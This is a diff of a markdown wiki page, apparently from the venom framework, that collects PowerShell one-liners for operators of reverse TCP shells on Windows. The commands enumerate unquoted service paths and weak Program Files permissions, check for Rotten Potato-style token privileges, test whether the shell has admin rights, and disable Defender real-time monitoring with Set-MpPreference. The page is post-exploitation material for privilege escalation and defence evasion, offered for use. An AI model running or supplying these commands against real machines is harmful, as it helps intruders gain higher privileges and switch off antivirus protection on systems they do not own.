@@ -162,16 +162,21 @@
 
     gwmi -class Win32_Service -Property Name, DisplayName, PathName, StartMode|Where {$_.StartMode -eq "Auto" -and $_.PathName -notlike "C:\Windows\*" -and $_.PathName -notlike '"*"'} | Select PathName,DisplayName,Name
 
+⭕ List Folder(s) Weak Permissions Recursive. 🔑 **Privileges:** UserLand
 
+    icacls $env:programfiles\* > $env:tmp\WeakDirs.txt;$check_ACL = get-content $env:tmp\WeakDirs.txt|findstr /I /C:"Everyone:"|findstr "(F) (R) (W)";If($check_ACL){Get-Content $env:tmp\WeakDirs.txt;remove-item $env:tmp\WeakDirs.txt -Force}
 
+⭕ Search for Rotten Potato Vulnerability. 🔑 **Privileges:** UserLand
 
-|Set-MpPreference -DisableRealtimeMonitoring $true|Disable AV Real time Monitoring|
-|$IsClientAdmin = [bool](([System.Security.Principal.WindowsIdentity]::GetCurrent()).groups -match "S-1-5-32-544");If($IsClientAdmin){echo "Running under Administrator Privileges"}Else{write-host "Running under UserLand Privileges"}|Check shell privileges|
+    cmd /R whoami /priv|findstr /i /C:"SeImpersonatePrivilege" /C:"SeAssignPrimaryPrivilege" /C:"SeTcbPrivilege" /C:"SeBackupPrivilege" /C:"SeRestorePrivilege" /C:"SeCreateTokenPrivilege" /C:"SeLoadDriverPrivilege" /C:"SeTakeOwnershipPrivilege" /C:"SeDebugPrivileges" > dellog.txt;$check_ACL = get-content dellog.txt|findstr /i /C:"Enabled";If($check_ACL){echo "[i] Rotten Potato Vulnerable Settings Found [Enabled] ..`n" > test.txt;Get-Content test.txt;Remove-Item test.txt -Force;Get-Content dellog.txt;remove-item dellog.txt -Force}Else{echo "[i] Rotten Potato not found in current system .."}
 
+⭕ Check reverse tcp shell privileges 🔑 **Privileges:** UserLand
 
-|gwmi -class Win32_Service -Property Name, DisplayName, PathName, StartMode\|Where {$\_.StartMode -eq "Auto" -and $\_.PathName -notlike "C:\Windows\*" -and $\_.PathName -notlike \'"\*"\'} \| select PathName,DisplayName,Name|List Remote-Host Unquoted Service Paths.|
-|icacls $env:programfiles\* > $env:tmp\WeakDirs.txt;$check_ACL = get-content $env:tmp\WeakDirs.txt\|findstr /I /C:"Everyone:"\|findstr "(F) (R) (W)";If($check_ACL){Get-Content $env:tmp\WeakDirs.txt;remove-item $env:tmp\WeakDirs.txt -Force}|List Folder(s) Weak Permissions Recursive.|
-|cmd /R whoami /priv\|findstr /i /C:"SeImpersonatePrivilege" /C:"SeAssignPrimaryPrivilege" /C:"SeTcbPrivilege" /C:"SeBackupPrivilege" /C:"SeRestorePrivilege" /C:"SeCreateTokenPrivilege" /C:"SeLoadDriverPrivilege" /C:"SeTakeOwnershipPrivilege" /C:"SeDebugPrivileges" > dellog.txt;$check_ACL = get-content dellog.txt\|findstr /i /C:"Enabled";If($check_ACL){echo "[i] Rotten Potato Vulnerable Settings Found [Enabled] ..`n" > test.txt;Get-Content test.txt;Remove-Item test.txt -Force;Get-Content dellog.txt;remove-item dellog.txt -Force}Else{echo "[i] Rotten Potato not found in current system .."}|Search for Rotten Potato Vulnerability.|
+    $IsClientAdmin = [bool](([System.Security.Principal.WindowsIdentity]::GetCurrent()).groups -match "S-1-5-32-544");If($IsClientAdmin){echo "[i] Running under Administrator Privileges .."}Else{write-host "[i] Running under UserLand Privileges .."}
+
+⭕ Disable AV Real time Monitoring 🔑 **Privileges:** UserLand
+
+    Set-MpPreference -DisableRealtimeMonitoring $True
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
